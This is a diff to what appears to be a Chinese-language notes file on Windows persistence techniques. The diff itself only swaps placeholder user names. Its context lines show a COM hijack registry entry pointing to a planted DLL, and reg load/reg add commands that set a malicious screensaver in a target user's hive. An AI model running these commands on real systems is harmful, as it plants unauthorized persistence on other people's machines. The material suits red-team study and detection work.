@@ -97,7 +97,7 @@ Remove-ItemProperty -Path "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run" 
 
 ```
 当前用户：%APPDATA%\Microsoft\Windows\Start Menu\Programs\Startup
-          （= C:\Users\<user>\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup）
+          （= C:\Users\<USER>\AppData\Roaming\Microsoft\Windows\Start Menu\Programs\Startup）
 所有用户：%ProgramData%\Microsoft\Windows\Start Menu\Programs\Startup
           （= C:\ProgramData\Microsoft\Windows\Start Menu\Programs\Startup）
 ```
@@ -378,7 +378,7 @@ Get-ChildItem "HKLM:\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Image File Exe
 
 ```
 HKCU\Software\Classes\CLSID\{<CLSID>}\InprocServer32
-    (默认值)      REG_SZ  = C:\Users\<u>\AppData\Roaming\Microsoft\wdh.dll
+    (默认值)      REG_SZ  = C:\Users\<USER>\AppData\Roaming\Microsoft\wdh.dll
     ThreadingModel REG_SZ = Both
 HKCU\Software\Classes\CLSID\{<CLSID>}\InprocServer32 下的 LoadWithoutCOM（REG_SZ，空串）可让 DLL 在无 COM 调用时也被加载
 HKCU\Software\Classes\CLSID\{<CLSID>}\TreatAs         ; 重定向到另一个 CLSID
@@ -494,7 +494,7 @@ reg add "HKLM\Software\Policies\Microsoft\Windows\Control Panel\Desktop" /v Scre
 离线挂载其他用户 hive（拿到 SAM/SYSTEM 后，给目标用户装屏保）：
 
 ```bat
-reg load HKU\TGT C:\Users\victim\NTUSER.DAT
+reg load HKU\TGT C:\Users\<USER>\NTUSER.DAT
 reg add "HKU\TGT\Control Panel\Desktop" /v SCRNSAVE.EXE /t REG_SZ /d "C:\ProgramData\Microsoft\wdh.scr" /f
 reg unload HKU\TGT
 ```
